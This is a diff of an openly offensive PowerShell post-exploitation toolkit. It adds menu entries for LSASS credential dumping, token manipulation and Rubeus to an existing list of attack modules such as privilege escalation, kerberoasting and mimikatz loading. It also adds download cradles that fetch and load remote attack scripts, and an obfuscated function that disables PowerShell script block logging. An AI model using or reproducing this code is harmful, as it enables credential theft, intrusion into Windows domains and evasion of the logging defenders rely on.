         $masterquestion = Read-Host -Prompt 'Please choose wisely, master:'
 
         Switch ($masterquestion) 
         {
-             1{Inveigh}
-             2{localreconmodules}
-             3{domainreconmodules}
-             4{privescmodules}
-             5{kernelexploits}
-	         6{UACBypass}
-	         7{SYSTEMShell}
-             8{kerberoasting}
-             9{kittielocal}
-             10{adidnsmenu}
-             11{sessionGopher}
-            12{inv-phantom}
-            13{sharpcradle -allthosedotnet}
-	        14{sharpcradle -web}
-            15{domainpassspray}
-	        16{mimiload}
-        
+			1{Inveigh}
+			2{localreconmodules}
+			3{domainreconmodules}
+			4{privescmodules}
+			5{kernelexploits}
+			6{UACBypass}
+			7{SYSTEMShell}
+			8{kerberoasting}
+			9{kittielocal}
+			10{adidnsmenu}
+			11{sessionGopher}
+                        12{inv-phantom}
+                        13{sharpcradle -allthosedotnet}
+			14{sharpcradle -web}
+                        15{domainpassspray}
+			16{mimiload}
+			17{lsassdumps}
+            18{TokenManipulation}
+            19{CustomRubeus}
     }
     }
- While ($masterquestion -ne 17)
+  While ($masterquestion -ne 20)
      
    
 }
+
+$Certify = (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/PowerSharpPack/master/PowerSharpBinaries/Invoke-Certify.ps1')
+$SystemDirectoryServicesProtocols = (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/SystemDirectoryServicesProtocols-Import.ps1')
+$viewdevobfs = (New-Object Net.WebClient).DownloadString($S3cur3Th1sSh1t_repo + '/Creds/master/obfuscatedps/viewdevobfs.ps1')
+$admodule = (new-object net.webclient).downloadstring($S3cur3Th1sSh1t_repo + '/Creds/master/PowershellScripts/ADModuleImport.ps1')
+
+function scriptblocklogbypass
+{
+  $GroupPolicyField = [ref].Assembly.GetType('System.Management.Automation.Utils')."GetFie`ld"('cachedGroupPolicySettings', 'N'+'onPublic,Static')
+  If ($GroupPolicyField) {
+        $GroupPolicyCache = $GroupPolicyField.GetValue($null)
+        If ($GroupPolicyCache['ScriptB'+'lockLogging']) {
+            $GroupPolicyCache['ScriptB'+'lockLogging']['EnableScriptB'+'lockLogging'] = 0
+            $GroupPolicyCache['ScriptB'+'lockLogging']['EnableScriptBlockInvocationLogging'] = 0
+        }
+        $val = [System.Collections.Generic.Dictionary[string,System.Object]]::new()
+        $val.Add('EnableScriptB'+'lockLogging', 0)
+        $val.Add('EnableScriptB'+'lockInvocationLogging', 0)
+        $GroupPolicyCache['HKEY_LOCAL_MACHINE\Software\Policies\Microsoft\Windows\PowerShell\ScriptB'+'lockLogging'] = $val
+  }
+}
+
